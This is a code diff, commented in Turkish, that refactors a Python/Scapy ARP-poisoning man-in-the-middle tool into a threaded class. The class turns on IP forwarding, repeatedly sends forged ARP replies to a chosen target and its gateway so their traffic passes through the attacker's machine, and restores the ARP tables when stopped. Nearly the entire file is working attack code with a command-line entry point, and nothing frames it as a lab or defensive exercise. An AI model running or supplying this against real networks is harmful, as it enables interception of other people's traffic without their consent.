@@ -1,58 +1,94 @@
-from scapy.all import Ether, ARP, srp, send
+from scapy.all import ARP, send, getmacbyip
+import threading
 import time
-import sys
+import subprocess
 
-def get_mac(ip):
-    """ İp Adresine Ait Mac'i bulur."""
-    ans, _ = srp(Ether(dst = "ff:ff:ff:ff:ff:ff")/ARP(pdst=ip), timeout=2, verbose=0)
-    return ans[0][1].src if ans else None
+class ARPPoison:
+    def __init__(self):
+        self.stop_event = threading.Event()
+        self.thread = None
+        self.target_ip = None
+        self.gateway_ip = None
 
-def enable_ip_forward():
-    """Linux'ta IP forwarding açar"""
-    with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
-        f.write("1")
+    def enable_forwarding(self):
+        """IP forwarding'i aktif eder."""
+        subprocess.call("echo 1 > /proc/sys/net/ipv4/ip_forward", shell=True)
         print("[+] IP forwarding açıldı")
 
-def spoof(target_ip, host_ip):
-    """ARP Zehirleme Yapar"""
-    target_mac = get_mac(target_ip)
-    if not target_mac:
-        return
-    packet = ARP(pdst=target_ip, hwdst = target_mac, psrc = host_ip, op='is_at')
-    send(packet, verbose=False)
-    print(f"[+] Zehirlendi: {target_ip} -> {host_ip} benim")
+    def disable_forwarding(self):
+        """IP forwarding'i kapatır."""
+        subprocess.call("echo 0 > /proc/sys/net/ipv4/ip_forward", shell=True)
 
-def restore(target_ip, host_ip):
-    """ARP Tablosunu Onarır"""
-    target_mac = get_mac(target_ip)
-    host_mac = get_mac(host_ip)
-    if not target_mac or not host_mac:
-        return
-    packet = ARP(pdst=target_ip, hwdst=target_mac, psrc=host_ip, hwsrc=host_mac, op='is-at')
-    print(f"[+] Onarıldı: {target_ip}")
+    def restore(self, target_ip, gateway_ip):
+        """ARP tablosunu eski haline getirir (Yunus'un op=2 ve hwsrc düzeltmesi)."""
+        target_mac = getmacbyip(target_ip)
+        gateway_mac = getmacbyip(gateway_ip)
+        if target_mac and gateway_mac:
+            # op=2 is-at cevabıdır. hwsrc eklenerek onarım garantiye alınır.
+            packet = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=gateway_ip, hwsrc=gateway_mac)
+            send(packet, count=4, verbose=False)
 
-def mitm_attack(target_ip, gateway_ip):
-    """MITM Saldırısını başlatır"""
-    enable_ip_forward()
+    def _poison_loop(self):
+        """Arka planda çalışacak sonsuz döngü (Thread)."""
+        target_mac = getmacbyip(self.target_ip)
+        gateway_mac = getmacbyip(self.gateway_ip)
 
-    print(f"[+] Hedef: {target_ip}")
-    print(f"[+] Gateway: {gateway_ip}")
-    print("[+] MITM başladı. Durdurmak için CTRL+C...\n")
+        if not target_mac or not gateway_mac:
+            print("[!] MAC adresleri bulunamadı. Çıkılıyor.")
+            return
 
-    try:
-        while True:
-            spoof(target_ip, gateway_ip) # Hedefe Gateway benim der
-            spoof(gateway_ip,target_ip) # Gateway'e Hedef benim der
+        print(f"[+] Hedef: {self.target_ip}")
+        print(f"[+] Gateway: {self.gateway_ip}")
+        print("[+] ARP zehirleme başladı...\n")
+        print("[!] MITM aktif. Durdurmak için CTRL+C...\n")
+
+        # stop_event tetiklenene kadar arka planda sessizce çalışır
+        while not self.stop_event.is_set():
+            send(ARP(op=2, pdst=self.target_ip, hwdst=target_mac, psrc=self.gateway_ip), verbose=False)
+            send(ARP(op=2, pdst=self.gateway_ip, hwdst=gateway_mac, psrc=self.target_ip), verbose=False)
             time.sleep(2)
-    except KeyboardInterrupt:
-        print("\n[!] Durduruluyor, ağ onarılıyor...")
-        restore(target_ip,gateway_ip)
-        restore(gateway_ip,target_ip)
+
+    def start(self, target_ip, gateway_ip):
+        """Main.py tarafından çağrılacak başlatma metodu."""
+        self.target_ip = target_ip
+        self.gateway_ip = gateway_ip
+        
+        self.enable_forwarding()
+        self.stop_event.clear()
+        
+        # Döngüyü ana programı bloklamaması için Thread içine alıyoruz
+        self.thread = threading.Thread(target=self._poison_loop)
+        self.thread.daemon = True
+        self.thread.start()
+
+    def stop(self):
+        """Main.py tarafından çağrılacak durdurma ve onarma metodu."""
+        print("\n[!] MITM durduruluyor, ağ onarılıyor...")
+        
+        self.stop_event.set() # Thread döngüsünü kırar
+        if self.thread:
+            self.thread.join() # Thread'in tamamen kapanmasını bekler
+            
+        if self.target_ip and self.gateway_ip:
+            self.restore(self.target_ip, self.gateway_ip)
+            print(f"[+] Onarıldı: {self.target_ip} <- {self.gateway_ip}")
+            self.restore(self.gateway_ip, self.target_ip)
+            
+        self.disable_forwarding()
         print("[+] MITM durduruldu, ağ eski haline döndü.")
 
+# Sadece bu dosya test edilmek istenirse çalışacak blok (Main.py'yi etkilemez)
 if __name__ == "__main__":
+    import sys
     if len(sys.argv) != 3:
-        print("Kullanım: sudo python3 mitm.py <hedef_ip> <gateway_ip>")
+        print("Kullanım: sudo python3 arp_poison.py <hedef_ip> <gateway_ip>")
         sys.exit(1)
-
-    mitm_attack(sys.argv[1], sys.argv[2])
+        
+    mitm = ARPPoison()
+    try:
+        mitm.start(sys.argv[1], sys.argv[2])
+        # Thread arkada çalışırken ana programın kapanmaması için boş bir döngü
+        while True:
+            time.sleep(1)
+    except KeyboardInterrupt:
+        mitm.stop()
